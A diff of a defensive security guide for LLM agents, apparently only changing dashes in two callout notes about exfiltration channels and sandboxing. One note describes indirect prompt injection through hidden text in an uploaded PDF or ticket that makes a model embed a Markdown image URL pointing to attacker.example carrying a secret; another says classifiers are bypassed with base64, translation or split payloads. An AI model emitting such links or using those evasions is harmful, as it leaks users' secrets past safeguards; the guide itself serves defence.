@@ -137,7 +137,7 @@ A **quarantined** model reads the untrusted text and may only fill in a schema: 
 People block email and forget the others: images and link previews, a URL that the agent "just looks up", a public comment, a file in a shared folder, a calendar invitation, a DNS query from the sandbox, error reports sent to a third party. List yours. For web access, allow a list of hosts, check again after *every* redirect, and block internal addresses (`localhost`, `10.*`, `169.254.169.254`), after resolving the name and not before.
 
 ```note pitfall Indirect injection exfiltrates secrets via Markdown images
-Even when an agent has zero outbound email or HTTP tools, hidden text inside an uploaded PDF or support ticket can instruct the model to embed `![](https://attacker.example/leak?d=SECRET)` inside an ordinary answer. The moment the user's browser renders that Markdown, it sends the secret straight to the attacker — bypassing every server-side tool guard. Lock down `img-src` in your Content Security Policy and strip untrusted image hosts during sanitisation.
+Even when an agent has zero outbound email or HTTP tools, hidden text inside an uploaded PDF or support ticket can instruct the model to embed `![](https://attacker.example/leak?d=SECRET)` inside an ordinary answer. The moment the user's browser renders that Markdown, it sends the secret straight to the attacker, bypassing every server-side tool guard. Lock down `img-src` in your Content Security Policy and strip untrusted image hosts during sanitisation.
 ```
 
 ## Sandboxes for generated code
@@ -147,7 +147,7 @@ A container of its own per run, no network or a strict list, no secrets in the e
 `eval` with a list of forbidden words is not a sandbox. Neither is asking the model whether the code is safe.
 
 ```note production Deterministic isolation (CSP + microVMs) vs output regexes
-Regex blocklists and prompt-injection classifiers (`Lakera Guard`, `Prompt Guard`, `NeMo Guardrails`) are useful speed bumps, never hard walls — attackers bypass them with base64, translation, or split payloads. Real production security lives in deterministic boundaries: strict `Content-Security-Policy` headers, server-side RBAC enforced before retrieval, egress allow-lists, and isolated microVM sandboxes (`E2B`, `Modal Sandboxes`, `Daytona`, or Firecracker) whenever generated code executes.
+Regex blocklists and prompt-injection classifiers (`Lakera Guard`, `Prompt Guard`, `NeMo Guardrails`) are useful speed bumps, never hard walls. Attackers bypass them with base64, translation, or split payloads. Real production security lives in deterministic boundaries: strict `Content-Security-Policy` headers, server-side RBAC enforced before retrieval, egress allow-lists, and isolated microVM sandboxes (`E2B`, `Modal Sandboxes`, `Daytona`, or Firecracker) whenever generated code executes.
 ```
 
 ## Your supply chain
